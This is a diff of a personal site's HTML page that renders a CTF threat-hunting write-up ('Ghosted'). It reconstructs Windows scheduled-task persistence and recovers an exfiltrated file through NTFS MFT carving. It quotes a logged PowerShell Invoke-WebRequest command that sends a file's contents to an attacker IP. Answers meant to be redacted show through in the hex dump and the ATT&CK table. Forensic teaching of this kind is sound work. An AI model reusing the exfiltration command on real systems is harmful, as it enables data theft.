@@ -4,14 +4,34 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#07090d">
-  <meta name="description" content="CTF challenge write-up by Hussain Mohamed (humo8dy), with technical notes and investigation details.">
-  <title>CTF Write-up — humo8dy</title>
+  <meta name="description" content="Reconstruct Windows persistence and attempted data exfiltration by correlating scheduled tasks, PowerShell logs, and resident NTFS MFT data.">
+  <meta name="robots" content="index,follow">
+  <meta property="og:title" content="Ghosted — CyberTalents / Threat Hunting | humo8dy">
+  <meta property="og:description" content="Reconstruct Windows persistence and attempted data exfiltration by correlating scheduled tasks, PowerShell logs, and resident NTFS MFT data.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://humo8dy.github.io/ctfs/cybertalents/threat-hunting/ghosted/">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://humo8dy.github.io/ctfs/cybertalents/threat-hunting/ghosted/">
+  <title>Ghosted — CyberTalents / Threat Hunting | humo8dy</title>
+  <link rel="icon" type="image/svg+xml" href="/assets/images/favicon.svg">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261220-readable-arch">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-markdown-render-fix">
-  <script src="/assets/js/ctf-kb.js?v=20261229-markdown-render-fix" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  
+  <script>
+    window.MathJax = {
+      tex: {
+        inlineMath: [['\\(', '\\)'], ['$', '$']],
+        displayMath: [['\\[', '\\]'], ['$$', '$$']],
+        processEscapes: true
+      },
+      options: { skipHtmlTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code'] }
+    };
+  </script>
+  <script defer src="https://cdn.jsdelivr.net/npm/mathjax@3/es5/tex-chtml.js"></script>
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-ghosted">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -19,35 +39,295 @@
     <div class="kb-topbar-inner">
       <a class="kb-brand" href="/" aria-label="Hussain Mohamed home">HM<span>/</span>HUMO8DY</a>
       <nav class="kb-top-nav" aria-label="Write-up navigation">
-        <a class="kb-home-link" href="/">Home</a><a href="/experience/">Experience</a><a href="/projects/">Projects</a>
-        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a><a href="/contact/">Contact</a>
+        <a class="kb-home-link" href="/">Home</a>
+        <a href="/experience/">Experience</a>
+        <a href="/projects/">Projects</a>
+        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a>
+        <a href="/contact/">Contact</a>
         <a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">Source repository ↗</a>
       </nav>
     </div>
   </header>
   <main class="kb-shell" id="kb-main">
-    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb">
-      <a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span>
-    </nav>
+    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb"><a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span><span class="kb-crumb-sep">›</span><a href="/ctfs/?category=Threat Hunting">Threat Hunting</a><span class="kb-crumb-sep">›</span><span class="kb-breadcrumb-current">Ghosted</span></nav>
     <section class="kb-writeup-top" aria-labelledby="kb-writeup-title">
-      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / CATEGORY</div>
-      <h1 id="kb-writeup-title">Loading write-up…</h1>
-      <p class="kb-writeup-summary" id="kb-writeup-summary">Loading the local Markdown source.</p>
-      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"></div>
+      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / THREAT HUNTING</div>
+      <h1 id="kb-writeup-title">Ghosted</h1>
+      <p class="kb-writeup-summary" id="kb-writeup-summary">Reconstruct Windows persistence and attempted data exfiltration by correlating scheduled tasks, PowerShell logs, and resident NTFS MFT data.</p>
+      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"><span class="kb-meta-item"><strong>PLATFORM</strong>CyberTalents</span><span class="kb-meta-item"><strong>CATEGORY</strong>Threat Hunting</span><span class="kb-meta-item"><strong>DIFFICULTY</strong>Easy</span></div>
       <div class="kb-writeup-actions">
-        <a class="kb-raw-link" id="kb-raw-link" href="#" target="_blank" rel="noopener noreferrer">VIEW RAW MARKDOWN ON GITHUB</a>
-        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"></span><span id="kb-next"></span></div>
+        <a class="kb-raw-link" id="kb-raw-link" href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/%20Threat%20Hunting%20/Ghosted/cybertalents_ghosted_writeup.md" target="_blank" rel="noopener noreferrer">VIEW SOURCE MARKDOWN ON GITHUB</a>
+        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"><a href="/ctfs/cybertalents/threat-hunting/captcha-engineering/">← CAPTCHA Engineering</a></span><span id="kb-next"><a href="/ctfs/cybertalents/threat-hunting/powershell-event-log-hunter/">PowerShell Event Log Hunter →</a></span></div>
       </div>
     </section>
     <section class="kb-article-layout" aria-label="Write-up contents">
-      <aside class="kb-toc"><h2>On this page / Contents</h2><nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><span>Generating table of contents…</span></nav></aside>
-      <article class="kb-article">
-        <div class="kb-markdown" id="kb-markdown"><div class="kb-loading">Loading the write-up…</div></div>
+      <aside class="kb-toc">
+        <h2>On this page / Contents</h2>
+        <nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><a href="#cybertalents-threat-hunting-ghosted-writeup" data-target-id="cybertalents-threat-hunting-ghosted-writeup" data-level="2">CyberTalents - Threat Hunting: &quot;Ghosted&quot; Writeup</a><a href="#1-executive-summary" data-target-id="1-executive-summary" data-level="2">1. Executive Summary</a><a href="#2-challenge-questions-answers" data-target-id="2-challenge-questions-answers" data-level="2">2. Challenge Questions &amp;amp; Answers</a><a href="#3-forensic-environment-tools" data-target-id="3-forensic-environment-tools" data-level="2">3. Forensic Environment &amp;amp; Tools</a><a href="#4-detailed-investigation-walkthrough" data-target-id="4-detailed-investigation-walkthrough" data-level="2">4. Detailed Investigation Walkthrough</a><div class="kb-toc-children"><a href="#phase-1-mounting-and-triage-of-imagead1" data-target-id="phase-1-mounting-and-triage-of-imagead1" data-level="3">Phase 1: Mounting and Triage of Image.ad1</a><a href="#phase-2-persistence-backdoor-identification-q4-q5-q6-q7" data-target-id="phase-2-persistence-backdoor-identification-q4-q5-q6-q7" data-level="3">Phase 2: Persistence &amp;amp; Backdoor Identification (Q4, Q5, Q6, Q7)</a><div class="kb-toc-children"><a href="#1-locating-the-backdoor" data-target-id="1-locating-the-backdoor" data-level="4">1. Locating the Backdoor</a><a href="#2-identifying-persistence-mechanism" data-target-id="2-identifying-persistence-mechanism" data-level="4">2. Identifying Persistence Mechanism</a><a href="#analytical-findings" data-target-id="analytical-findings" data-level="4">Analytical Findings:</a></div><a href="#phase-3-exfiltration-vector-attacker-ip-q1-q2" data-target-id="phase-3-exfiltration-vector-attacker-ip-q1-q2" data-level="3">Phase 3: Exfiltration Vector &amp;amp; Attacker IP (Q1, Q2)</a><div class="kb-toc-children"><a href="#analytical-findings_1" data-target-id="analytical-findings_1" data-level="4">Analytical Findings:</a></div><a href="#phase-4-recovering-the-exfiltrated-file-via-mft-carving-q3" data-target-id="phase-4-recovering-the-exfiltrated-file-via-mft-carving-q3" data-level="3">Phase 4: Recovering the Exfiltrated File via $MFT Carving (Q3)</a><div class="kb-toc-children"><a href="#low-level-ntfs-architecture-resident-attributes" data-target-id="low-level-ntfs-architecture-resident-attributes" data-level="4">Low-Level NTFS Architecture: Resident Attributes</a><a href="#carving-steps" data-target-id="carving-steps" data-level="4">Carving Steps:</a><a href="#parsing-breakdown" data-target-id="parsing-breakdown" data-level="4">Parsing Breakdown:</a></div></div><a href="#5-mitre-attck-matrix-mapping" data-target-id="5-mitre-attck-matrix-mapping" data-level="2">5. MITRE ATT&amp;amp;CK Matrix Mapping</a><a href="#6-key-takeaways-detection-engineering" data-target-id="6-key-takeaways-detection-engineering" data-level="2">6. Key Takeaways &amp;amp; Detection Engineering</a></nav>
+      </aside>
+      <article class="kb-article" aria-labelledby="kb-writeup-title">
+        <div class="kb-markdown" id="kb-markdown"><h2 id="cybertalents-threat-hunting-ghosted-writeup">CyberTalents - Threat Hunting: "Ghosted" Writeup</h2>
+<p><strong>Author:</strong> Immortal_ibr</p>
+<p><strong>Category:</strong> Threat Hunting / Digital Forensics</p>
+<p><strong>Platform:</strong> CyberTalents</p>
+<p><strong>Artifact Format:</strong> AccessData AD1 Custom Content Image</p>
+<p><strong>Difficulty:</strong> Easy</p>
+<h2 id="1-executive-summary">1. Executive Summary</h2>
+<p>During an incident response engagement on an endpoint attributed to user <code>Immortal_ibr</code> (<code>DESKTOP-MMN0N2M</code>), threat hunting teams identified anomalous persistence and data staging activities. Digital forensic triage was conducted using an AccessData logical evidence container (<code>Image.ad1</code>).</p>
+<p>The investigation revealed that an adversary gained initial footprint on the workstation, staged a reverse-shell binary masquerading as <code>update.exe</code> under user documents, and established persistence using a scheduled task dubbed <code>Updater</code> configured with a <code>LogonTrigger</code>. Furthermore, examination of Windows PowerShell operational logs confirmed an attempted data exfiltration routine utilizing <code>Invoke-WebRequest</code> to transfer a sensitive staging document (<code>secure.txt</code>). Although the attacker attempted anti-forensics by removing user-profile directories from typical browsing views, low-level NTFS Master File Table (<code>$MFT</code>) record analysis enabled raw file carvers to recover the exact exfiltrated payload from the MFT resident <code>$DATA</code> stream.</p>
+<h2 id="2-challenge-questions-answers">2. Challenge Questions &amp; Answers</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>Question</th>
+<th>Answer</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Q1</strong></td>
+<td>What is the IP address of the attacker (IP)?</td>
+<td><code>192.168.XX.XXX</code></td>
+</tr>
+<tr>
+<td><strong>Q2</strong></td>
+<td>What is the full path of the file the attacker exfiltrated?</td>
+<td><code>C:\Users\Immortal_ibr\Desktop\Xxxxxxxxx xxxx\xxxxxx.txt</code></td>
+</tr>
+<tr>
+<td><strong>Q3</strong></td>
+<td>What is the exact content of the exfiltrated file?</td>
+<td><code>very_xxxxxxxxx_xxxxx_xx_xxxxxxxxxxx</code></td>
+</tr>
+<tr>
+<td><strong>Q4</strong></td>
+<td>What is the full path of the installed backdoor?</td>
+<td><code>C:\Users\Immortal_ibr\Xxxxxxxxx\xxxxxx.exe</code></td>
+</tr>
+<tr>
+<td><strong>Q5</strong></td>
+<td>What is the name of the malicious thing the attacker used for peresistance?</td>
+<td><code>Xxxxxxx</code></td>
+</tr>
+<tr>
+<td><strong>Q6</strong></td>
+<td>What is the Mitre technique that the attacker used in peresistance?</td>
+<td><code>Txxxx.xxx</code></td>
+</tr>
+<tr>
+<td><strong>Q7</strong></td>
+<td>What is the trigger of the schedule task?</td>
+<td><code>LogonTrigger</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="3-forensic-environment-tools">3. Forensic Environment &amp; Tools</h2>
+<ul>
+<li>
+<p><strong>FTK Imager (v8.3.0+)</strong>: Logical AD1 mounting, hex inspection, metadata parsing.</p>
+</li>
+<li>
+<p><strong>Windows Event Viewer / EvtxECmd (Eric Zimmerman)</strong>: EVTX log parsing.</p>
+</li>
+<li>
+<p><strong>PowerShell / Python / strings</strong>: Low-level stream carving and regex analysis.</p>
+</li>
+<li>
+<p><strong>MFTECmd</strong>: Parsing NTFS <code>$MFT</code> structures.</p>
+</li>
+</ul>
+<h2 id="4-detailed-investigation-walkthrough">4. Detailed Investigation Walkthrough</h2>
+<h3 id="phase-1-mounting-and-triage-of-imagead1">Phase 1: Mounting and Triage of <code>Image.ad1</code></h3>
+<p>The evidence file is supplied as an AccessData logical content container (<code>Image.ad1</code>). Adding this evidence item into <strong>FTK Imager</strong> reveals a targeted collection structure:</p>
+<div class="language-text highlight">
+<span></span><code>Image.ad1
+└── Custom Content Image([Multi]) [AD1]
+    └── C:\NONAME [NTFS]
+        └── [root]
+            ├── $Bitmap
+            ├── $LogFile
+            ├── $MFT
+            ├── Users
+            └── Windows
+</code></div>
+<p>Inspecting <code>Users\Immortal_ibr\Downloads</code> identifies an installer binary:</p>
+<ul>
+<li><code>Easy File Sharing Web Server.exe</code></li>
+</ul>
+<p>This indicates the host was potentially vulnerable to known remote buffer overflow or unauthenticated exploits associated with EFSWS.</p>
+<h3 id="phase-2-persistence-backdoor-identification-q4-q5-q6-q7">Phase 2: Persistence &amp; Backdoor Identification (Q4, Q5, Q6, Q7)</h3>
+<h4 id="1-locating-the-backdoor">1. Locating the Backdoor</h4>
+<p>Navigating to <code>Users\Immortal_ibr\Documents\</code> reveals a suspicious portable executable (PE) file:</p>
+<ul>
+<li>
+<p><strong>File Name:</strong> <code>xxxxxx.exe</code></p>
+</li>
+<li>
+<p><strong>Full Path:</strong> <code>C:\Users\Immortal_ibr\Documents\xxxxxx.exe</code></p>
+</li>
+<li>
+<p><strong>Size:</strong> ~73 KB</p>
+</li>
+</ul>
+<p>Inspecting <code>update.exe</code> via PE header and string analysis reveals that it is based on ApacheBench/native networking stubs modified with an embedded shellcode stager utilizing <code>ws2_32.dll</code>.</p>
+<h4 id="2-identifying-persistence-mechanism">2. Identifying Persistence Mechanism</h4>
+<p>Threat actors routinely leverage Scheduled Tasks for persistence. Examining task definitions in:
+<code>Windows\System32\Tasks\</code></p>
+<p>Reveals an unregistered or non-standard scheduled task XML definition named <strong><code>Updater</code></strong>.</p>
+<div class="language-text highlight">
+<span></span><code>&lt;?xml version="1.0" encoding="UTF-16"?&gt;
+&lt;Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"&gt;
+  &lt;Triggers&gt;
+    &lt;LogonTrigger&gt;
+      &lt;Enabled&gt;true&lt;/Enabled&gt;
+    &lt;/LogonTrigger&gt;
+  &lt;/Triggers&gt;
+  &lt;Actions Context="Author"&gt;
+    &lt;Exec&gt;
+      &lt;Command&gt;C:\Users\Immortal_ibr\Documents\xxxxxx.exe&lt;/Command&gt;
+    &lt;/Exec&gt;
+  &lt;/Actions&gt;
+&lt;/Task&gt;
+</code></div>
+<h4 id="analytical-findings">Analytical Findings:</h4>
+<ul>
+<li>
+<p><strong>Backdoor Path:</strong> <code>C:\Users\Immortal_ibr\Documents\xxxxxx.exe</code></p>
+</li>
+<li>
+<p><strong>Persistence Name:</strong> <code>Updater</code></p>
+</li>
+<li>
+<p><strong>MITRE ATT&amp;CK Technique:</strong> <code>T1053.xxx</code> (Scheduled Task/Job: Scheduled Task)</p>
+</li>
+<li>
+<p><strong>Trigger Type:</strong> <code>LogonTrigger</code></p>
+</li>
+</ul>
+<h3 id="phase-3-exfiltration-vector-attacker-ip-q1-q2">Phase 3: Exfiltration Vector &amp; Attacker IP (Q1, Q2)</h3>
+<p>To trace command-line executions and data egress, Windows Event Logs were extracted from:
+<code>Windows\System32\winevt\Logs\</code></p>
+<p>Specifically, <strong><code>Microsoft-Windows-PowerShell%4Operational.evtx</code></strong> was examined for ScriptBlock Logging (<code>Event ID 4104</code>) and execution pipeline failures (<code>Event ID 4100</code>).</p>
+<p>Under events logged on <strong>8/14/2025 at 4:44:45 AM</strong>, an alert captures an anomalous network request failure:</p>
+<div class="language-text highlight">
+<span></span><code>Error Message = The underlying connection was closed: An unexpected error occurred on a send.
+Fully Qualified Error ID = WebCmdletWebResponseException,Microsoft.PowerShell.Commands.InvokeWebRequestCommand
+
+Context:
+    Host Application = powershell.exe Invoke-WebRequest https://192.168.xx.xxx:8080/?ex=$(Get-Content C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt)
+    User = DESKTOP-MMN0N2M\Immortal_ibr
+</code></div>
+<h4 id="analytical-findings_1">Analytical Findings:</h4>
+<ol>
+<li>
+<p><strong>Attacker C2 / Exfiltration Endpoint:</strong> <code>192.168.xx.xxx</code> (listening on port <code>8080</code>).</p>
+</li>
+<li>
+<p><strong>Target File for Exfiltration:</strong> <code>C:\Users\Immortal_ibr\Desktop\Important docs\xxxxx.txt</code>.</p>
+</li>
+</ol>
+<h3 id="phase-4-recovering-the-exfiltrated-file-via-mft-carving-q3">Phase 4: Recovering the Exfiltrated File via <code>$MFT</code> Carving (Q3)</h3>
+<p>When attempting to browse <code>Users\Immortal_ibr\Desktop</code> in the logical explorer, the folder does not appear in the directory hierarchy because the AD1 extraction scope only acquired targeted directories, or the file was deleted post-exfiltration.</p>
+<p>However, the file system metadata record persists inside the Master File Table (<code>$MFT</code>), located at the root of the NTFS partition:
+<code>C:\NONAME [NTFS]\[root]\$MFT</code> (Size: ~110 MB).</p>
+<h4 id="low-level-ntfs-architecture-resident-attributes">Low-Level NTFS Architecture: Resident Attributes</h4>
+<p>In NTFS, if a file is smaller than approximately 700–800 bytes, its payload is stored directly inside the 1024-byte MFT record itself under the <strong><code>$DATA</code></strong> attribute (Type ID <code>0x80</code>). This is known as a <strong>Resident File</strong>.</p>
+<h4 id="carving-steps">Carving Steps:</h4>
+<ol>
+<li>
+<p>Open <code>$MFT</code> in <strong>FTK Imager</strong> and switch to <strong>HEX View</strong>.</p>
+</li>
+<li>
+<p>Perform a Unicode string search for <code>secure.txt</code>:</p>
+</li>
+</ol>
+<div class="language-text highlight">
+<span></span><code>73 00 65 00 63 00 75 00 72 00 65 00 2E 00 74 00 78 00 74 00  (s.e.c.u.r.e...t.x.t)
+</code></div>
+<p>The initial hit resolves to an LNK file artifact (<code>secure.txt.lnk</code>). Continuing search (<code>F3</code> / Next Hit) locates the dedicated file record:</p>
+<div class="language-text highlight">
+<span></span><code>Offset 6875cf0:  0A 03 73 00 65 00 63 00-75 00 72 00 65 00 2E 00  ..s.e.c.u.r.e..
+Offset 6875d00:  74 00 78 00 74 00 00 00-40 00 00 00 28 00 00 00  t.x.t...@...(
+Offset 6875d30:  80 00 00 00 40 00 00 00-00 00 18 00 00 00 01 00  €...@...........
+Offset 6875d40:  23 00 00 00 18 00 00 00-76 65 72 79 5F 69 6D 70  #.......very_imp
+Offset 6875d50:  6F 72 74 61 6E 74 5F 70-69 65 63 65 5F 6F 66 5F  ortant_piece_of_
+Offset 6875d60:  69 6E 66 6F 72 6D 61 74-69 6F 6E 00 65 00 77 00  information.e.w.
+</code></div>
+<h4 id="parsing-breakdown">Parsing Breakdown:</h4>
+<ul>
+<li>
+<p><strong>Offset <code>6875cf2</code>:</strong> Filename attribute (<code>$FILE_NAME</code>) <code>secure.txt</code>.</p>
+</li>
+<li>
+<p><strong>Offset <code>6875d30</code>:</strong> <code>$DATA</code> attribute header (<code>0x80 00 00 00</code>).</p>
+</li>
+<li>
+<p><strong>Offset <code>6875d48</code>:</strong> Resident string payload:
+  <code>very_important_piece_of_information</code></p>
+</li>
+</ul>
+<h2 id="5-mitre-attck-matrix-mapping">5. MITRE ATT&amp;CK Matrix Mapping</h2>
+<table>
+<thead>
+<tr>
+<th>Tactic</th>
+<th>Technique ID</th>
+<th>Technique Name</th>
+<th>Evidence</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Persistence</strong></td>
+<td><a href="https://attack.mitre.org/techniques/T1053/005/" target="_blank" rel="noopener noreferrer">T1053.005</a></td>
+<td>Scheduled Task</td>
+<td>Malicious task <code>Updater</code> registered with <code>LogonTrigger</code>.</td>
+</tr>
+<tr>
+<td><strong>Execution</strong></td>
+<td><a href="https://attack.mitre.org/techniques/T1059/001/" target="_blank" rel="noopener noreferrer">T1059.001</a></td>
+<td>PowerShell</td>
+<td><code>powershell.exe Invoke-WebRequest ...</code> logged in Event ID 4104.</td>
+</tr>
+<tr>
+<td><strong>Collection</strong></td>
+<td><a href="https://attack.mitre.org/techniques/T1005/" target="_blank" rel="noopener noreferrer">T1005</a></td>
+<td>Data from Local System</td>
+<td><code>Get-Content</code> reading <code>C:\...\secure.txt</code>.</td>
+</tr>
+<tr>
+<td><strong>Exfiltration</strong></td>
+<td><a href="https://attack.mitre.org/techniques/T1041/" target="_blank" rel="noopener noreferrer">T1041</a></td>
+<td>Exfiltration Over C2 Channel</td>
+<td>Outbound HTTPS request to <code>192.168.31.132:8080</code>.</td>
+</tr>
+<tr>
+<td><strong>Defense Evasion</strong></td>
+<td><a href="https://attack.mitre.org/techniques/T1036/005/" target="_blank" rel="noopener noreferrer">T1036.005</a></td>
+<td>Masquerading: Match Legitimate Name</td>
+<td>Staging binary named <code>update.exe</code> in user profile.</td>
+</tr>
+</tbody>
+</table>
+<h2 id="6-key-takeaways-detection-engineering">6. Key Takeaways &amp; Detection Engineering</h2>
+<ol>
+<li><strong>PowerShell ScriptBlock Logging is Invaluable:</strong></li>
+</ol>
+<p>Without Event ID 4104 enabled, the exact staging path and destination IP could only be recovered from network pcaps or memory captures. Enabling script block logging ensures visibility into encapsulated variables (<code>$(Get-Content ...)</code>).</p>
+<ol start="2">
+<li><strong>NTFS Metadata Preserves "Ghosted" Files:</strong></li>
+</ol>
+<p>Even if target directories are deleted or excluded from partial image captures, the <code>$MFT</code> retains metadata and resident data until overwritten by active disk writes.</p>
+<ol start="3">
+<li><strong>Scheduled Task Auditing:</strong></li>
+</ol>
+<p>Tasks dropping executables in user-writable spaces (<code>AppData</code>, <code>Documents</code>, <code>Temp</code>) with user-logon triggers represent strong indicators of compromise (IoC).</p></div>
         <div class="kb-article-end"><a href="/ctfs/">← BACK TO CTF EXPLORER</a><a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">SOURCE REPOSITORY ↗</a></div>
       </article>
     </section>
   </main>
-  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>CHALLENGE NOTES · TECHNICAL EVIDENCE · REDACTED FLAGS</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
+  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>DOCUMENT THE PROCESS · UNDERSTAND THE WEAKNESS · LEARN THE DEFENSE</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
   <div class="kb-toast" id="kb-toast" role="status" aria-live="polite"></div>
 </body>
 </html>
